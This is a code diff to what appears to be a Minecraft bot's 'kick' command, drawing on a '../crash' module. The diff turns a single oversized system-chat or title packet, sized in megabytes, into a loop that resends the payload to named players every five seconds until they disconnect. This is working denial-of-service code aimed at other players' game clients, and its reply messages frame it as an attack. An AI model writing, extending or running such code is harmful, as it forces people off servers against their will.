@@ -2,11 +2,11 @@
 
 const {
     TELEPORT_INTERVAL_MS,
+    CHAT_METHOD_INTERVAL_MS,
     punishPayload,
     tpTargetFor,
     kickTargetFor,
-    chatKick,
-    rememberedChatRefs
+    fixedChatPayload
 } = require('../crash');
 const { cleanName, isUuid, isIp } = require('../filter');
 
@@ -158,21 +158,44 @@ function parseMethod(args) {
     return { asked, rest };
 }
 
-// The oversized system-chat packet instead of the teleport. `chatKick` sizes
-// itself on the bot's own connection, so one call is all a target needs. Several
-// targets are several calls, and the first refusal stops the rest instead of
-// firing at a server that has already said no.
-async function runChatKick(ctx, targets, tellraw = false) {
+// The oversized payload is calculated once at the start and reused every five
+// seconds for as long as the target stays online. The loop lives on the bot
+// under `key`, so `kick stop` ends it with every other kick loop.
+function keepChatKicking(ctx, items, tellraw = false) {
+    const bot = ctx.bot;
+    const loops = bot.kickLoops instanceof Map
+        ? bot.kickLoops
+        : (bot.kickLoops = new Map());
+    const prepared = [];
+    for (const item of items) {
+        const payload = fixedChatPayload(ctx, item.target, { tellraw });
+        if (!payload.ok) return { ok: false, error: payload.error, done: prepared };
+        prepared.push({ ...item, payload });
+    }
+    for (const item of prepared) {
+        if (!item.stillOnline() || !ctx.run(item.payload.command)) {
+            return { ok: false, error: 'Core is not ready; nothing was sent.', done: prepared };
+        }
+    }
     const done = [];
-    for (const target of targets) {
-        const result = await chatKick(ctx, target, { tellraw });
-        if (!result.ok) return { ok: false, error: result.error, done };
+    for (const item of prepared) {
+        clearInterval(loops.get(item.key));
+        const send = () => {
+            if (!item.stillOnline()) {
+                clearInterval(loops.get(item.key));
+                loops.delete(item.key);
+                return;
+            }
+            ctx.run(item.payload.command);
+        };
+        const timer = setInterval(send, CHAT_METHOD_INTERVAL_MS);
+        timer.unref?.();
+        loops.set(item.key, timer);
         done.push({
-            target,
-            refs: result.refs,
-            chars: result.chars,
-            bytes: result.bytes,
-            cached: result.cached
+            target: item.target,
+            refs: item.payload.refs,
+            chars: item.payload.chars,
+            bytes: item.payload.bytes
         });
     }
     return { ok: true, done };
@@ -181,30 +204,9 @@ async function runChatKick(ctx, targets, tellraw = false) {
 function chatReply(done, tellraw = false) {
     const first = done[0];
     const names = done.map(entry => entry.target).join(', ');
-    const remembered = done.every(entry => entry.cached) ? ' (remembered)' : '';
-    const kind = tellraw ? 'tellraw' : 'title';
+    const kind = tellraw ? 'tellraw' : 'title subtitle';
     return `Kicking ${done.length}: oversized silent ${kind}, ${first.refs} refs ` +
-        `(~${(first.bytes / 1048576).toFixed(1)} MB)${remembered} at the biggest size this server ` +
-        `delivers, that connection only: ${names}`;
-}
-
-// Sent before the probe starts: sizing takes a probe per binary-search step and
-// a miss waits out its timeout, so the caller hears the target and the method
-// at once instead of sitting through the search.
-function chatAck(method, targets) {
-    const kind = method === 'chat' ? 'tellraw' : 'title';
-    return `Kicking ${targets.length} with method ${method}: sizing the oversized silent ${kind} ` +
-        `on this connection, then firing it at ${targets.join(', ')}...`;
-}
-
-// A size found by an earlier kick is checked, not searched for, so the greeting
-// says which of the two is about to happen.
-function chatAckFor(ctx, method, targets) {
-    const tellraw = method === 'chat';
-    const remembered = rememberedChatRefs(ctx, tellraw);
-    if (!remembered) return chatAck(method, targets);
-    return `Kicking ${targets.length} with method ${method}: reusing the ${remembered}-ref size ` +
-        `this server delivered last time, then firing it at ${targets.join(', ')}...`;
+        `(~${(first.bytes / 1048576).toFixed(1)} MB), every 5 seconds until they leave: ${names}`;
 }
 
 module.exports = {
@@ -261,8 +263,13 @@ module.exports = {
             if (!everyone.length) return ctx.reply(`Nobody online matches ${spec.value}.`);
 
             if (CHAT_METHODS.has(method)) {
-                ctx.reply(chatAckFor(ctx, method, [spec.value]));
-                const result = await runChatKick(ctx, [spec.value], method === 'chat');
+                const stillOnline = () => bot.online instanceof Map &&
+                    [...bot.online.keys()].some(key => key !== self);
+                const result = keepChatKicking(ctx, [{
+                    target: spec.value,
+                    key: `${method}:${spec.value}`,
+                    stillOnline
+                }], method === 'chat');
                 if (!result.ok) return ctx.reply(result.error);
                 return ctx.reply(chatReply(result.done, method === 'chat'));
             }
@@ -298,9 +305,15 @@ module.exports = {
         if (!hits.length) return ctx.reply(`Nobody online matches ${raw}.`);
 
         if (CHAT_METHODS.has(method)) {
-            const names = hits.map(player => player.name);
-            ctx.reply(chatAckFor(ctx, method, names));
-            const result = await runChatKick(ctx, names, method === 'chat');
+            const items = hits.map(player => {
+                const key = cleanName(player.name);
+                return {
+                    target: player.name,
+                    key: `${method}:${key}`,
+                    stillOnline: () => bot.online instanceof Map && bot.online.has(key)
+                };
+            });
+            const result = keepChatKicking(ctx, items, method === 'chat');
             if (!result.ok) return ctx.reply(result.error);
             return ctx.reply(chatReply(result.done, method === 'chat'));
         }
